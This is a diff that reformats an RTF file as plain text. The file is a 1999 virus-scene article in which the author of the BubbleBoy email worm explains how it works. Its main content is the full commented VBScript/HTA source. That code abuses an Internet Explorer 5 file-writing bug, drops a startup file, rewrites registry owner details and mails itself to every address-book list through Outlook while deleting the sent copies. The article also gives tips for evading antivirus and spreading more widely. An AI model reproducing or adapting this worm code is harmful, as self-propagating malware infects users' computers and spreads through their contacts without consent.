@@ -1,322 +1,308 @@
-{\rtf1\ansi\deff0\deftab720{\fonttbl{\f0\fswiss MS Sans Serif;}{\f1\froman\fcharset2 Symbol;}{\f2\fmodern\fprq1\fcharset238 Courier New;}{\f3\fnil Courier Neu;}}
-{\colortbl\red0\green0\blue0;\red192\green192\blue192;}
-\deflang1031\pard\plain\f2\fs16\cf1 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
-\par 
-\par BubbleBoy
-\par ---------
-\par 
-\par 
-\par 1) Worm Name:
-\par 
-\par OUTLOOK.BubbleBoy, also known as VBS.BubbleBoy and I-Worm.BubbleBoy.
-\par 
-\par 
-\par 2) Author:
-\par 
-\par Zulu
-\par 
-\par 
-\par 3) Origin:
-\par 
-\par Argentina
-\par 
-\par 
-\par 4) Description:
-\par 
-\par First email worm (without using attachments). It uses a vulnerability
-\par discovered by Georgi Guninski in which many versions of Internet Explorer 5
-\par allow any HTML file or email to write files without ActiveX authorization.
-\par 
-\par When viewing the email in Outlook or Outlook Express, the VBScript code in
-\par it will create "UPDATE.HTA" in startup directory. This will only work in
-\par english and spanish Windows versions. This file will be run at next startup
-\par it will change the registered owner to "BubbleBoy" and the registered
-\par organization to "Vandelay Industries". Then it will try to use Outlook to
-\par send the email worm to all contacts of each list of the address book. The
-\par email subject will be "BubbleBoy is back!" and the body will have the text
-\par "The BubbleBoy incident, pictures and sounds" and a link to an url.
-\par 
-\par The Outlook code won't be run if the "HKEY_LOCAL_MACHINE\\Software\\OUTLOOK
-\par .BubbleBoy\\" registry key has the "OUTLOOK.BubbleBoy 1.0 by Zulu" value, or
-\par "OUTLOOK.BubbleBoy 1.1 by Zulu" in case of the 1.1 version. If it doesn't
-\par exist it will be created, so the mails won't be send more than one time.
-\par 
-\par So, "UPDATE.HTA" will be created when viewing the email in Outlook or
-\par Outlook Express, because of this, the little payload (changing the
-\par registration information) will work on both email clients, but the email
-\par worm will be send in Outlook only.
-\par 
-\par 
-\par 5) Changes between 1.0 and 1.1:
-\par 
-\par The HTA file used at startup is now VBScript encoded.
-\par 
-\par 
-\par 6) Why using a HTA file?:
-\par 
-\par The bug that the worm uses lets you create files, but all files created
-\par using that bug will have garbage characters at the beginning and a few at
-\par the end. That garbage are really headers from type libraries for scriptlets
-\par code.
-\par 
-\par That is the reason why it's used a HTA file instead of a JS or VBS, those
-\par files would be better because they won't open any window, but they won't
-\par run with that garbage. In HTA that code will be just text, and since I used
-\par the same color for background and for the text, those characters won't be
-\par seen. Then, when I need to write text I change the text color to black
-\par instead of grey.
-\par 
-\par It is used a HTA file instead of a HTML file because in HTA the code won't
-\par need ActiveX authorization like in the other.
-\par 
-\par 
-\par 7) Can a worm of this type be in the wild considering that a patch was
-\par    already created?:
-\par 
-\par Yes, this was shown by Kak, that uses the same bug but it uses a totally
-\par new way of spreading. It adds the HTML code to a signature in Outlook
-\par Express, so for the first time a virus/worm is using Outlook Express in a
-\par "nice" way (instead of using VBA's SendKeys for example).
-\par Also, what is great of Kak is that, from my point of view, is the first
-\par email infector, is not a worm. It adds itself to the emails that the user
-\par sends, is not always the same email like BubbleBoy, so, it is infecting
-\par emails.
-\par 
-\par Anyway, BubbleBoy was just a proof, it wasn't though for that, for being in
-\par the wild, besides being spreaded by someone, it should have different email
-\par 's subjects and bodies, a normal subject like "Hi!" or no subject at all.
-\par Or maybe answering other mails (the problem here is that there won't be
-\par emails of all the people in the address book to answer, but using both
-\par methods would be fine).
-\par 
-\par About the patch, many people just don't use Windows Update at all (normally
-\par the same people that get infected with viruses). Also, the worm will work
-\par in Windows 98 SE, the patch was not available when that was out.
-\par 
-\par Anyway, this method won't be useful in the future, but I think that we may
-\par see more email virus/worms using other methods. :)
-\par 
-\par 
-\par 8) Why supporting only two languages?, why not using VBScript to get the
-\par    startup directory?:
-\par 
-\par When the email is read, the code in it is not able to use dangerous objects
-\par like WScript.Shell (with the exception of the object used in the bug, which
-\par was marked as safe when it really wasn't).
-\par It is not like a VBS file, is like a HTML file, with the difference that
-\par the window asking for permission doesn't exist, the email will just give an
-\par error if the code tries to use any of those objects.
-\par So the code couldn't know the startup directory, it has to just try some
-\par fixed paths.
-\par 
-\par 
-\par 9) Why my AV program is not able to detect the worm in EML and MSG files?:
-\par 
-\par Emails are stored in different ways according to the email client, each has it's
-\par own "email database format". So for detecting the worm in the email it would be too difficult
-\par for AV programs, they should support all of them.
-\par 
-\par Email clients also let you save the email in a single file, for example,
-\par EML files are from Outlook Express and MSG files are from Outlook (I
-\par included the worm in those formats because those are the programs in which
-\par it works, maybe it could work in other email clients that use Windows/
-\par Internet Explorer to show HTML code, but I didn't test that).
-\par 
-\par But only some AV programs are able to look inside them, others will only
-\par detect the auxiliary file that the worm uses for spreading (the HTA file).
-\par This is not too good, because someone instead of using the email code to
-\par create a HTA file could use it to overwrite WIN.COM with garbage for
-\par example, or other important files, and those AV programs won't be able to
-\par detect that kind of malware.
-\par 
-\par Anyway, this is a very difficult thing for them, they will never be able to
-\par support all email clients database formats to catch the malware code in
-\par emails before is run. Many AV programs now say they have ways of dealing
-\par with these kind of things, some using some kind of proxy for emails, but I
-\par didn't saw that working so I won't speak about something I'm not sure how
-\par it works.
-\par 
-\par 
-\par 10) Explained source:
-\par 
-\par The code I write to create the worm is really the HTA file only, this file
-\par when run will create the message in Oulook, that is the way I had the worm
-\par in an email message. Anyway all the code in the email message is also in
-\par the HTA file, it needs that to create the message. So I will only explain
-\par the code in the HTA file, not the one in the email message.
-\par 
-\par This source is from 1.0 version, anyway 1.1 is the same but using VBScript
-\par encoding.
-\par 
-\par This is only a short explanation for people that know something of VBScript
-\par it doesn't explains each line of code.
-\par 
-\par Between the lines is the HTA file without the garbage characters, comments
-\par and explanations lines starting with "*":
-\par 
-\par ---------------------------------------------------------------------------
-\par 
-\par * Before "<html>" in the original HTA file were the garbage characters.
-\par 
-\par <html>
-\par <head>
-\par <title>
-\par Update
-\par </title>
-\par </head>
-\par 
-\par * Background and text in the same color, this way the garbage that was
-\par   before "<html>" won't be seen.
-\par 
-\par <body bgcolor="#c0c0c0" text="#c0c0c0">
-\par <script language="VBScript">
-\par 
-\par * In case of any error (Outlook not installed for example), it won't be
-\par   seen and it will go on with the next line.
-\par 
-\par On Error Resume Next
-\par 
-\par * Creates the WScript.Shell object so it can read and modify the registry.
-\par 
-\par Set Jerry = CreateObject("WScript.Shell")
-\par 
-\par * Modifies the Windows' registration information by modifying the registry.
-\par 
-\par Jerry.RegWrite "HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\RegisteredOwner","BubbleBoy"
-\par Jerry.RegWrite "HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\RegisteredOrganization","Vandelay Industries"
-\par 
-\par * Checks the registry key that says if the worm was already run.
-\par 
-\par George = Jerry.RegRead("HKEY_LOCAL_MACHINE\\Software\\OUTLOOK.BubbleBoy\\")
-\par If George <> "OUTLOOK.BubbleBoy 1.0 by Zulu" Then
-\par 
-\par * Creates the necessary objects to use Outlook.
-\par 
-\par Set Elaine = CreateObject("Outlook.Application")
-\par Set Seinfeld = Elaine.GetNameSpace("MAPI")
-\par 
-\par * Reads each address list in the address book. So this way it will send an
-\par   email for each address list.
-\par 
-\par For Each Cosmo In Seinfeld.AddressLists
-\par 
-\par * Checks if the address list is not empty.
-\par 
-\par If Cosmo.AddressEntries.Count <> 0 Then
-\par 
-\par * Creates email message.
-\par 
-\par Set Kramer = Elaine.CreateItem(0)
-\par 
-\par * Adds each address of the address list to the BCC part of the email.
-\par 
-\par For Costanza = 1 To Cosmo.AddressEntries.Count
-\par Set Bennice = Cosmo.AddressEntries(Costanza)
-\par If Costanza = 1 Then
-\par Kramer.BCC = Bennice.Address
-\par Else
-\par Kramer.BCC = Kramer.BCC & "; " & Bennice.Address
-\par End If
-\par Next
-\par 
-\par * Sets email's subject.
-\par 
-\par Kramer.Subject = "BubbleBoy is back!"
-\par 
-\par * It opens itself to write the code to the email body. So the HTA file
-\par   could be created by the email. It also replaces in the file path "%20"
-\par   with an space and "%FA" with "\'da" (to work in spanish Windows' version).
-\par 
-\par Set Jason = CreateObject("Scripting.FileSystemObject")
-\par Set Michael = Jason.OpenTextFile(Replace(Replace(Replace(Location.PathName,"/",""),"%20"," "),"%FA","\'da"),1)
-\par Richards = False
-\par Do While Michael.AtEndOfStream = False
-\par Alexander = Michael.ReadLine
-\par If Richards = False Then
-\par 
-\par * It searches for "<html>" in itself, so the garbage characters before that
-\par   won't be copied to the script of the email message.
-\par 
-\par If Right(Alexander,6) = "<" & "html>" Then
-\par Richards = True
-\par Julia = """<" & "html>"""
-\par End If
-\par Else
-\par If Left(Alexander,7) = "<" & "/html>" Then
-\par Julia = Julia & " & Chr(13) & Chr(10) & ""<" & "/html>"""
-\par Richards = False
-\par Else
-\par 
-\par * It stores the HTA code (the code of itself without the garbage characters
-\par   ) in a variable to
-\par   then use it in the HTML email message.
-\par 
-\par Julia = Julia & " & Chr(13) & Chr(10) & """ & Replace(Alexander,"""","""""") & """"
-\par End If
-\par End If
-\par Loop
-\par Michael.Close
-\par 
-\par * This is the most important line of code, it creates all the code of the
-\par   HTML email message. First it uses HTML code for the message text, color
-\par   and style. Then it uses the bug discovered by Georgi Guninski to create
-\par   the HTA file using the code from the "Julia" variable. It also uses the
-\par   "Newman" function with the "Julia" variable, this will be explained
-\par   where the function code is.
-\par 
-\par Kramer.HTMLBody = "<" & "html>" & Chr(13) & Chr(10) & "<" & "head>" & Chr(13) & Chr(10) & "<" & "title>" & Chr(13) & Chr(10) & "BubbleBoy is back!" & Chr(13) & Chr(10) & "<" & "/title>" & Chr(13) & Chr(10) & "<" & "/head>" & Chr(13) & Chr(10) & "<" & "body alink=""#ffffff"" bgcolor=""#000000"" link=""#ffffff"" text=""#ffffff"" vlink=""#ffffff"">" & Chr(13) & Chr(10) & "<" & "font face=""arial"" size=""4"">" & Chr(13) & Chr(10) & "<" & "strong>" & Chr(13) & Chr(10) & "The BubbleBoy incident, pictures and sounds" & Chr(13) & Chr(10) & "<" & "/strong>" & Chr(13) & Chr(10) & "<" & "br>" & Chr(13) & Chr(10) & "<" & "br>" & Chr(13) & Chr(10) & "<" & "a href=""http://www.towns.com/dorms/tom/bblboy.htm"">http://www.towns.com/dorms/tom/bblboy.htm<" & "/a>" & Chr(13) & Chr(10) & "<" & "/font>" & Chr(13) & Chr(10) & "<" & "object classid=""clsid:06290BD5-48AA-11D2-8432-006008C3FBFC"" id=""Vandelay"">" & Chr(13) & Chr(10) & "<" & "/object>" & Chr(13) & Chr(10) & "<" & "object classid=""clsid:06290BD5-48AA-11D2-8432-006008C3FBFC"" id=""SoupNazi"">" & Chr(13) & Chr(10) & "<" & "/object>" & Chr(13) & Chr(10) & "<" & "script language=""VBScript"">" & Chr(13) & Chr(10) & "On Error Resume Next" & Chr(13) & Chr(10) & "Vandelay.Path = ""C:\\WINDOWS\\START MENU\\PROGRAMS\\STARTUP\\UPDATE.HTA""" & Chr(13) & Chr(10) & "Vandelay.Doc = " & Newman(Julia) & Chr(13) & Chr(10) & "Vandelay.Write" & Chr(13) & Chr(10) & "SoupNazi.Path = ""C:\\WINDOWS\\MEN\'da INICIO\\PROGRAMAS\\INICIO\\UPDATE.HTA""" & Chr(13) & Chr(10) & "SoupNazi.Doc = " & Newman(Julia) & Chr(13) & Chr(10) & "SoupNazi.Write" & Chr(13) & Chr(10) & "<" & "/script>" & Chr(13) & Chr(10) & "<" & "/body>" & Chr(13) & Chr(10) & "<" & "/html>" & Chr(13) & Chr(10)
-\par 
-\par * It uses a property so the email will be deleted after sending instead of
-\par   being copied to the "Sent items" folder.
-\par 
-\par Kramer.DeleteAfterSubmit = True
-\par 
-\par * Sends the email message.
-\par 
-\par Kramer.Send
-\par End If
-\par Next
-\par 
-\par * Creates the registry key so the emails won't be send again.
-\par 
-\par Jerry.RegWrite "HKEY_LOCAL_MACHINE\\Software\\OUTLOOK.BubbleBoy\\","OUTLOOK.BubbleBoy 1.0 by Zulu"
-\par End If
-\par 
-\par * This function is used so the email client won't confuse the HTML tags
-\par   written in the VBScript code with the real HTML tags. Anyway, the truth
-\par   is that the only one really needed to replace is "</script>".
-\par 
-\par Function Newman(Moops)
-\par Newman = Replace(Moops,"<h","<"" & ""h")
-\par Newman = Replace(Newman,"<t","<"" & ""t")
-\par Newman = Replace(Newman,"<b","<"" & ""b")
-\par Newman = Replace(Newman,"<s","<"" & ""s")
-\par Newman = Replace(Newman,"<f","<"" & ""f")
-\par Newman = Replace(Newman,"</","<"" & ""/")
-\par End Function
-\par </script>
-\par 
-\par * Changes text color so the text could be read since it will no longer have
-\par   the same color as the background.
-\par 
-\par <font color="#000000">
-\par <strong>
-\par 
-\par * Shows message so the user would delete the file. Since it was a HTA file
-\par   it will display the file. Using VBScript code to close the window will
-\par   ask for permission to the user to do that, so it was better not to try to
-\par   close it.
-\par 
-\par System error, delete "UPDATE.HTA" from the startup folder to solve this problem.
-\par </strong>
-\par </font>
-\par </body>
-\par </html>
-\par ---------------------------------------------------------------------------
-\par 
-\par Zulu
-\par 
-\par 
-\par =-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
-\par }
+=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+
+BubbleBoy
+---------
+
+1) Worm Name:
+
+OUTLOOK.BubbleBoy, also known as VBS.BubbleBoy and I-Worm.BubbleBoy.
+
+2) Author:
+
+Zulu
+
+3) Origin:
+
+Argentina
+
+4) Description:
+
+First email worm (without using attachments). It uses a vulnerability
+discovered by Georgi Guninski in which many versions of Internet Explorer 5
+allow any HTML file or email to write files without ActiveX authorization.
+
+When viewing the email in Outlook or Outlook Express, the VBScript code in
+it will create "UPDATE.HTA" in startup directory. This will only work in
+english and spanish Windows versions. This file will be run at next startup
+it will change the registered owner to "BubbleBoy" and the registered
+organization to "Vandelay Industries". Then it will try to use Outlook to
+send the email worm to all contacts of each list of the address book. The
+email subject will be "BubbleBoy is back!" and the body will have the text
+"The BubbleBoy incident, pictures and sounds" and a link to an url.
+
+The Outlook code won't be run if the "HKEY_LOCAL_MACHINE\Software\OUTLOOK
+.BubbleBoy\" registry key has the "OUTLOOK.BubbleBoy 1.0 by Zulu" value, or
+"OUTLOOK.BubbleBoy 1.1 by Zulu" in case of the 1.1 version. If it doesn't
+exist it will be created, so the mails won't be send more than one time.
+
+So, "UPDATE.HTA" will be created when viewing the email in Outlook or
+Outlook Express, because of this, the little payload (changing the
+registration information) will work on both email clients, but the email
+worm will be send in Outlook only.
+
+5) Changes between 1.0 and 1.1:
+
+The HTA file used at startup is now VBScript encoded.
+
+6) Why using a HTA file?:
+
+The bug that the worm uses lets you create files, but all files created
+using that bug will have garbage characters at the beginning and a few at
+the end. That garbage are really headers from type libraries for scriptlets
+code.
+
+That is the reason why it's used a HTA file instead of a JS or VBS, those
+files would be better because they won't open any window, but they won't
+run with that garbage. In HTA that code will be just text, and since I used
+the same color for background and for the text, those characters won't be
+seen. Then, when I need to write text I change the text color to black
+instead of grey.
+
+It is used a HTA file instead of a HTML file because in HTA the code won't
+need ActiveX authorization like in the other.
+
+7) Can a worm of this type be in the wild considering that a patch was
+   already created?:
+
+Yes, this was shown by Kak, that uses the same bug but it uses a totally
+new way of spreading. It adds the HTML code to a signature in Outlook
+Express, so for the first time a virus/worm is using Outlook Express in a
+"nice" way (instead of using VBA's SendKeys for example).
+Also, what is great of Kak is that, from my point of view, is the first
+email infector, is not a worm. It adds itself to the emails that the user
+sends, is not always the same email like BubbleBoy, so, it is infecting
+emails.
+
+Anyway, BubbleBoy was just a proof, it wasn't though for that, for being in
+the wild, besides being spreaded by someone, it should have different email
+'s subjects and bodies, a normal subject like "Hi!" or no subject at all.
+Or maybe answering other mails (the problem here is that there won't be
+emails of all the people in the address book to answer, but using both
+methods would be fine).
+
+About the patch, many people just don't use Windows Update at all (normally
+the same people that get infected with viruses). Also, the worm will work
+in Windows 98 SE, the patch was not available when that was out.
+
+Anyway, this method won't be useful in the future, but I think that we may
+see more email virus/worms using other methods. :)
+
+8) Why supporting only two languages?, why not using VBScript to get the
+   startup directory?:
+
+When the email is read, the code in it is not able to use dangerous objects
+like WScript.Shell (with the exception of the object used in the bug, which
+was marked as safe when it really wasn't).
+It is not like a VBS file, is like a HTML file, with the difference that
+the window asking for permission doesn't exist, the email will just give an
+error if the code tries to use any of those objects.
+So the code couldn't know the startup directory, it has to just try some
+fixed paths.
+
+9) Why my AV program is not able to detect the worm in EML and MSG files?:
+
+Emails are stored in different ways according to the email client, each has it's
+own "email database format". So for detecting the worm in the email it would be too difficult
+for AV programs, they should support all of them.
+
+Email clients also let you save the email in a single file, for example,
+EML files are from Outlook Express and MSG files are from Outlook (I
+included the worm in those formats because those are the programs in which
+it works, maybe it could work in other email clients that use Windows/
+Internet Explorer to show HTML code, but I didn't test that).
+
+But only some AV programs are able to look inside them, others will only
+detect the auxiliary file that the worm uses for spreading (the HTA file).
+This is not too good, because someone instead of using the email code to
+create a HTA file could use it to overwrite WIN.COM with garbage for
+example, or other important files, and those AV programs won't be able to
+detect that kind of malware.
+
+Anyway, this is a very difficult thing for them, they will never be able to
+support all email clients database formats to catch the malware code in
+emails before is run. Many AV programs now say they have ways of dealing
+with these kind of things, some using some kind of proxy for emails, but I
+didn't saw that working so I won't speak about something I'm not sure how
+it works.
+
+10) Explained source:
+
+The code I write to create the worm is really the HTA file only, this file
+when run will create the message in Oulook, that is the way I had the worm
+in an email message. Anyway all the code in the email message is also in
+the HTA file, it needs that to create the message. So I will only explain
+the code in the HTA file, not the one in the email message.
+
+This source is from 1.0 version, anyway 1.1 is the same but using VBScript
+encoding.
+
+This is only a short explanation for people that know something of VBScript
+it doesn't explains each line of code.
+
+Between the lines is the HTA file without the garbage characters, comments
+and explanations lines starting with "*":
+
+---------------------------------------------------------------------------
+
+* Before "<html>" in the original HTA file were the garbage characters.
+
+<html>
+<head>
+<title>
+Update
+</title>
+</head>
+
+* Background and text in the same color, this way the garbage that was
+  before "<html>" won't be seen.
+
+<body bgcolor="#c0c0c0" text="#c0c0c0">
+<script language="VBScript">
+
+* In case of any error (Outlook not installed for example), it won't be
+  seen and it will go on with the next line.
+
+On Error Resume Next
+
+* Creates the WScript.Shell object so it can read and modify the registry.
+
+Set Jerry = CreateObject("WScript.Shell")
+
+* Modifies the Windows' registration information by modifying the registry.
+
+Jerry.RegWrite "HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\RegisteredOwner","BubbleBoy"
+Jerry.RegWrite "HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\RegisteredOrganization","Vandelay Industries"
+
+* Checks the registry key that says if the worm was already run.
+
+George = Jerry.RegRead("HKEY_LOCAL_MACHINE\Software\OUTLOOK.BubbleBoy\")
+If George <> "OUTLOOK.BubbleBoy 1.0 by Zulu" Then
+
+* Creates the necessary objects to use Outlook.
+
+Set Elaine = CreateObject("Outlook.Application")
+Set Seinfeld = Elaine.GetNameSpace("MAPI")
+
+* Reads each address list in the address book. So this way it will send an
+  email for each address list.
+
+For Each Cosmo In Seinfeld.AddressLists
+
+* Checks if the address list is not empty.
+
+If Cosmo.AddressEntries.Count <> 0 Then
+
+* Creates email message.
+
+Set Kramer = Elaine.CreateItem(0)
+
+* Adds each address of the address list to the BCC part of the email.
+
+For Costanza = 1 To Cosmo.AddressEntries.Count
+Set Bennice = Cosmo.AddressEntries(Costanza)
+If Costanza = 1 Then
+Kramer.BCC = Bennice.Address
+Else
+Kramer.BCC = Kramer.BCC & "; " & Bennice.Address
+End If
+Next
+
+* Sets email's subject.
+
+Kramer.Subject = "BubbleBoy is back!"
+
+* It opens itself to write the code to the email body. So the HTA file
+  could be created by the email. It also replaces in the file path "%20"
+  with an space and "%FA" with "Ú" (to work in spanish Windows' version).
+
+Set Jason = CreateObject("Scripting.FileSystemObject")
+Set Michael = Jason.OpenTextFile(Replace(Replace(Replace(Location.PathName,"/",""),"%20"," "),"%FA","Ú"),1)
+Richards = False
+Do While Michael.AtEndOfStream = False
+Alexander = Michael.ReadLine
+If Richards = False Then
+
+* It searches for "<html>" in itself, so the garbage characters before that
+  won't be copied to the script of the email message.
+
+If Right(Alexander,6) = "<" & "html>" Then
+Richards = True
+Julia = """<" & "html>"""
+End If
+Else
+If Left(Alexander,7) = "<" & "/html>" Then
+Julia = Julia & " & Chr(13) & Chr(10) & ""<" & "/html>"""
+Richards = False
+Else
+
+* It stores the HTA code (the code of itself without the garbage characters
+  ) in a variable to
+  then use it in the HTML email message.
+
+Julia = Julia & " & Chr(13) & Chr(10) & """ & Replace(Alexander,"""","""""") & """"
+End If
+End If
+Loop
+Michael.Close
+
+* This is the most important line of code, it creates all the code of the
+  HTML email message. First it uses HTML code for the message text, color
+  and style. Then it uses the bug discovered by Georgi Guninski to create
+  the HTA file using the code from the "Julia" variable. It also uses the
+  "Newman" function with the "Julia" variable, this will be explained
+  where the function code is.
+
+Kramer.HTMLBody = "<" & "html>" & Chr(13) & Chr(10) & "<" & "head>" & Chr(13) & Chr(10) & "<" & "title>" & Chr(13) & Chr(10) & "BubbleBoy is back!" & Chr(13) & Chr(10) & "<" & "/title>" & Chr(13) & Chr(10) & "<" & "/head>" & Chr(13) & Chr(10) & "<" & "body alink=""#ffffff"" bgcolor=""#000000"" link=""#ffffff"" text=""#ffffff"" vlink=""#ffffff"">" & Chr(13) & Chr(10) & "<" & "font face=""arial"" size=""4"">" & Chr(13) & Chr(10) & "<" & "strong>" & Chr(13) & Chr(10) & "The BubbleBoy incident, pictures and sounds" & Chr(13) & Chr(10) & "<" & "/strong>" & Chr(13) & Chr(10) & "<" & "br>" & Chr(13) & Chr(10) & "<" & "br>" & Chr(13) & Chr(10) & "<" & "a href=""http://www.towns.com/dorms/tom/bblboy.htm"">http://www.towns.com/dorms/tom/bblboy.htm<" & "/a>" & Chr(13) & Chr(10) & "<" & "/font>" & Chr(13) & Chr(10) & "<" & "object classid=""clsid:06290BD5-48AA-11D2-8432-006008C3FBFC"" id=""Vandelay"">" & Chr(13) & Chr(10) & "<" & "/object>" & Chr(13) & Chr(10) & "<" & "object classid=""clsid:06290BD5-48AA-11D2-8432-006008C3FBFC"" id=""SoupNazi"">" & Chr(13) & Chr(10) & "<" & "/object>" & Chr(13) & Chr(10) & "<" & "script language=""VBScript"">" & Chr(13) & Chr(10) & "On Error Resume Next" & Chr(13) & Chr(10) & "Vandelay.Path = ""C:\WINDOWS\START MENU\PROGRAMS\STARTUP\UPDATE.HTA""" & Chr(13) & Chr(10) & "Vandelay.Doc = " & Newman(Julia) & Chr(13) & Chr(10) & "Vandelay.Write" & Chr(13) & Chr(10) & "SoupNazi.Path = ""C:\WINDOWS\MENÚ INICIO\PROGRAMAS\INICIO\UPDATE.HTA""" & Chr(13) & Chr(10) & "SoupNazi.Doc = " & Newman(Julia) & Chr(13) & Chr(10) & "SoupNazi.Write" & Chr(13) & Chr(10) & "<" & "/script>" & Chr(13) & Chr(10) & "<" & "/body>" & Chr(13) & Chr(10) & "<" & "/html>" & Chr(13) & Chr(10)
+
+* It uses a property so the email will be deleted after sending instead of
+  being copied to the "Sent items" folder.
+
+Kramer.DeleteAfterSubmit = True
+
+* Sends the email message.
+
+Kramer.Send
+End If
+Next
+
+* Creates the registry key so the emails won't be send again.
+
+Jerry.RegWrite "HKEY_LOCAL_MACHINE\Software\OUTLOOK.BubbleBoy\","OUTLOOK.BubbleBoy 1.0 by Zulu"
+End If
+
+* This function is used so the email client won't confuse the HTML tags
+  written in the VBScript code with the real HTML tags. Anyway, the truth
+  is that the only one really needed to replace is "</script>".
+
+Function Newman(Moops)
+Newman = Replace(Moops,"<h","<"" & ""h")
+Newman = Replace(Newman,"<t","<"" & ""t")
+Newman = Replace(Newman,"<b","<"" & ""b")
+Newman = Replace(Newman,"<s","<"" & ""s")
+Newman = Replace(Newman,"<f","<"" & ""f")
+Newman = Replace(Newman,"</","<"" & ""/")
+End Function
+</script>
+
+* Changes text color so the text could be read since it will no longer have
+  the same color as the background.
+
+<font color="#000000">
+<strong>
+
+* Shows message so the user would delete the file. Since it was a HTA file
+  it will display the file. Using VBScript code to close the window will
+  ask for permission to the user to do that, so it was better not to try to
+  close it.
+
+System error, delete "UPDATE.HTA" from the startup folder to solve this problem.
+</strong>
+</font>
+</body>
+</html>
+---------------------------------------------------------------------------
+
+Zulu
+
+=-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
  
